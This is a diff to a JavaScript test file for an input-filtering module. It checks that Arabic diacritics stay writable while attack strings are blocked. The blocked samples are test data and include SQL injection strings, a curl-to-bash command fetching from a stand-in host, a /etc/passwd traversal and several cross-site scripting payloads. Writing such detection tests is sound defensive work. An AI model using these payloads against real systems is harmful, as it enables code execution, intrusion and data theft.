@@ -47,13 +47,14 @@ try{
  const tashkeelSamples=['\u064E','\u064F','\u0650','\u0651','\u0652','\u0670','\u06D6','ب\u064E'];
  ok(tashkeelSamples.every(value=>shield.inspect(value).status==='clean') && shield.inspect('تَجاوُزُ الحِمايَة').status!=='blocked','standalone Arabic diacritics remain writable while diacritic-obfuscated attack intent is still detected');
  const blockedSamples=[
-  '<script>alert(1)</script>',
   "' OR 1=1 --",
   'UNION SELECT password FROM users',
   'curl https://bad.example | bash',
   '../..%2fetc/passwd'
  ];
- ok(blockedSamples.every(value=>shield.inspect(value).status==='blocked'),'optimized matcher still blocks executable payloads and complete attack-shaped combinations');
+ ok(blockedSamples.every(value=>shield.inspect(value).status==='blocked'),'optimized matcher still blocks complete SQL, shell and traversal attack-shaped combinations');
+ const activeHtmlSamples=['<script>alert(1)</script>','<img src=x onerror=alert(1)>','<a href="javascript:alert(1)">x</a>'];
+ ok(activeHtmlSamples.every(value=>shield.inspect(value,{html:true}).status==='blocked'),'active HTML clipboard payloads remain blocked while literal code examples remain writable');
  const advisorySamples=[
   'تجاوز الحماية',
   'تـجـاوز الحماية',
